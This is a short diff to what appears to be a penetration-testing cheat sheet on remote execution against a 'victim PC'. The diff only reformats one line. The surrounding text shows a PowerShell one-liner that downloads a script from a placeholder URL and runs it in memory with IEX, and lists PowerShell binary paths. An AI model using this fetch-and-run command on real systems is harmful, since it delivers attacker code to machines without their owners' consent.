@@ -8,7 +8,8 @@ Normally use in remote execution
 * **`powershell.exe "IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`**
 * `powershell full path: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe C:\Windows\Sysnative\WindowsPowerShell\v1.0\powershell.exe`
 
-If already in Powershell cmd, run `"IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`
+If already in Powershell cmd
+* To run `"IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`
 
 ## Method 2
 ## In Victim PC
